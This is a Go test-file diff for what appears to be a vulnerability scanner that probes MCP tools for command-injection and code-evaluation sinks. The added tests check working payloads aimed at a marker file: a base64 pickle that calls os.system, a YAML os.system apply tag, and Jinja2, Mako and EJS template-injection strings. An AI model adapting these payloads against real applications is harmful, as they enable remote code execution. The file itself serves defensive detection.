@@ -243,19 +243,32 @@ func TestCMDPayloadsAndMarkers(t *testing.T) {
 			t.Fatal("invalid or reused marker")
 		}
 		seen[marker] = true
+		markerPath, canaryPath := "/workspace/"+marker, "/restricted/fixture-file"
 		for _, tc := range []struct {
 			rule  string
 			count int
-		}{{cmdInjection, 8}, {cmdCodeEval, 4}} {
+		}{{cmdInjection, 8}, {cmdCodeEval, 10}} {
 			payloads := commandPayloads(tc.rule, marker, "fixture-file")
 			if len(payloads) != tc.count || len(payloads) > 12 {
 				t.Fatalf("%s payload count %d, want %d", tc.rule, len(payloads), tc.count)
 			}
-			for _, payload := range payloads {
-				if !strings.Contains(payload, "/workspace/"+marker) || !strings.Contains(payload, "/restricted/fixture-file") {
-					t.Fatalf("%s payload missing dual oracle targets: %q", tc.rule, payload)
+			for i, payload := range payloads {
+				decoded := payload
+				if raw, err := base64.StdEncoding.DecodeString(payload); err == nil {
+					decoded = string(raw)
 				}
-				if tc.rule == cmdCodeEval {
+				if !strings.Contains(payload, markerPath) && !strings.Contains(decoded, markerPath) {
+					t.Fatalf("%s payload missing marker target: %q", tc.rule, payload)
+				}
+				if tc.rule == cmdInjection || i < 4 {
+					if !strings.Contains(payload, canaryPath) {
+						t.Fatalf("%s payload missing canary target: %q", tc.rule, payload)
+					}
+				}
+				if tc.rule == cmdCodeEval && i >= 4 && !strings.Contains(decoded, "touch "+markerPath) && !strings.Contains(decoded, "writeFileSync('"+markerPath+"'") {
+					t.Fatalf("eval payload missing marker action: %q", payload)
+				}
+				if tc.rule == cmdCodeEval && i < 4 {
 					if strings.ContainsAny(payload, " \t\r\n") {
 						t.Fatalf("eval payload contains whitespace: %q", payload)
 					}
@@ -272,6 +285,139 @@ func TestCMDPayloadsAndMarkers(t *testing.T) {
 	assertFSOutcome(t, result, err, model.NotApplicable, "")
 	result, err = v.VerifyResource(nil, config.Config{}, nil, sandbox.SessionFixtures{}, "other", "", "")
 	assertFSOutcome(t, result, err, model.NotApplicable, "")
+}
+
+func TestCMDCodeEvalPayloadPriority(t *testing.T) {
+	marker := newCMDMarker()
+	const fileID = "fixture-file"
+	markerPath := "/workspace/" + marker
+	full := commandPayloads(cmdCodeEval, marker, fileID)
+	if len(full) != 10 {
+		t.Fatalf("full eval payload count = %d, want 10", len(full))
+	}
+	for _, protocol := range []int{0, 2} {
+		encoded := base64PickleSystemTouch(markerPath, protocol)
+		raw, err := base64.StdEncoding.DecodeString(encoded)
+		if err != nil {
+			t.Fatal(err)
+		}
+		wantPrefix := []byte("cos\nsystem\n")
+		if protocol == 2 {
+			wantPrefix = append([]byte{0x80, 0x02}, wantPrefix...)
+		}
+		if !strings.HasPrefix(string(raw), string(wantPrefix)) || !strings.Contains(string(raw), "touch "+markerPath) || !strings.HasSuffix(string(raw), "tR.") {
+			t.Fatalf("protocol %d pickle bytes = %q", protocol, raw)
+		}
+	}
+	cases := []struct {
+		name, hint, want string
+	}{
+		{"pickle", "pickle.loads", base64PickleSystemTouch(markerPath, 0)},
+		{"joblib", "joblib.load", base64PickleSystemTouch(markerPath, 0)},
+		{"cloudpickle", "cloudpickle.load", base64PickleSystemTouch(markerPath, 0)},
+		{"pandas", "pandas.read_pickle", base64PickleSystemTouch(markerPath, 0)},
+		{"yaml", "yaml.unsafe_load_all", `!!python/object/apply:os.system ["touch ` + markerPath + `"]`},
+		{"full_load", "yaml.full_load", `!!python/object/apply:os.system ["touch ` + markerPath + `"]`},
+		{"jinja", "jinja2.Template", `{{ self.__init__.__globals__['__builtins__']['__import__']('os').system('touch ` + markerPath + `') }}`},
+		{"mako", "mako.template.Template", `${__import__('os').system('touch ` + markerPath + `')}`},
+		{"ejs", "ejs.render", `<%= global.process.mainModule.require('node:fs').writeFileSync('` + markerPath + `','') %>`},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			payloads := commandPayloadsForSink(cmdCodeEval, tc.hint, marker, fileID)
+			if len(payloads) != len(full) || payloads[0] != tc.want {
+				t.Fatalf("hint %q: count=%d first=%q, want %q", tc.hint, len(payloads), payloads[0], tc.want)
+			}
+			got := slices.Clone(payloads)
+			want := slices.Clone(full)
+			slices.Sort(got)
+			slices.Sort(want)
+			if !slices.Equal(got, want) {
+				t.Fatal("prioritized payloads do not cover the complete bounded list")
+			}
+		})
+	}
+	for _, hint := range []string{"", "unknown", "git", "   "} {
+		if got := commandPayloadsForSink(cmdCodeEval, hint, marker, fileID); !slices.Equal(got, full) {
+			t.Fatalf("hint %q changed unknown-family payload order", hint)
+		}
+	}
+	if got := commandPayloadsForSink(cmdCodeEval, " JINJA2.Template ", marker, fileID); got[0] != cases[6].want {
+		t.Fatalf("case-insensitive jinja hint first payload = %q", got[0])
+	}
+	if got := commandPayloadsForSink(cmdCodeEval, "mako.template.Template", marker, fileID); !strings.HasPrefix(got[1], `{{ `) {
+		t.Fatalf("mako hint did not prioritize jinja after mako: second = %q", got[1])
+	}
+}
+
+func TestCMDCodeEvalSinkHintPriority(t *testing.T) {
+	payloadMarker := func(payload string) string {
+		if marker := cmdMarkerPattern.FindString(payload); marker != "" {
+			return marker
+		}
+		if raw, err := base64.StdEncoding.DecodeString(payload); err == nil {
+			return cmdMarkerPattern.FindString(string(raw))
+		}
+		return ""
+	}
+	cases := []struct {
+		name    string
+		hint    string
+		matches func(string) bool
+	}{
+		{"pickle", "pickle.loads", func(payload string) bool {
+			raw, err := base64.StdEncoding.DecodeString(payload)
+			return err == nil && strings.HasPrefix(string(raw), "cos\nsystem\n") && strings.Contains(string(raw), "touch /workspace/")
+		}},
+		{"yaml", "yaml.unsafe_load_all", func(payload string) bool {
+			return strings.HasPrefix(payload, `!!python/object/apply:os.system ["touch /workspace/`)
+		}},
+		{"jinja", "jinja2.Template", func(payload string) bool {
+			return strings.HasPrefix(payload, `{{ self.__init__.__globals__`)
+		}},
+		{"mako", "mako.template.Template", func(payload string) bool {
+			return strings.HasPrefix(payload, `${__import__('os').system('touch /workspace/`)
+		}},
+		{"ejs", "ejs.render", func(payload string) bool {
+			return strings.HasPrefix(payload, `<%= global.process.mainModule.require('node:fs')`)
+		}},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			fixtures, _ := fsFixtures(t)
+			workspace, err := fixtures.NewWorkspace()
+			if err != nil {
+				t.Fatal(err)
+			}
+			var payloads []string
+			peer := contractPeer{
+				ctx:  t.Context(),
+				init: func() error { return nil },
+				call: func(_ string, args map[string]any) (mcpclient.CallResult, error) {
+					payload := args["path"].(string)
+					payloads = append(payloads, payload)
+					if len(payloads) == 1 {
+						marker := payloadMarker(payload)
+						if marker == "" {
+							t.Fatalf("missing marker in prioritized payload: %q", payload)
+						}
+						if err := os.WriteFile(filepath.Join(workspace.Workspace(), marker), nil, 0o600); err != nil {
+							return mcpclient.CallResult{}, err
+						}
+					}
+					return fsText(t, ""), nil
+				},
+				waitFSSettle: func(context.Context, time.Duration, time.Duration) ([]sandbox.FSEvent, error) { return nil, nil },
+			}
+			tool := mcpclient.LiveTool{Name: "eval", InputSchema: json.RawMessage(fsSchema)}
+			v := CMDVerifier{SinkHint: tc.hint, wait: func(context.Context, time.Duration) error { return nil }}
+			res, err := v.Verify(peer, config.Config{}, fixtures, workspace, cmdCodeEval, tool, "path")
+			assertFSOutcome(t, res, err, model.Confirmed, "")
+			if len(payloads) != 1 || !tc.matches(payloads[0]) {
+				t.Fatalf("hint %q prioritized payload = %v, want family %s", tc.hint, payloads, tc.name)
+			}
+		})
+	}
 }
 
 func TestCMDArgInjectionPayloads(t *testing.T) {
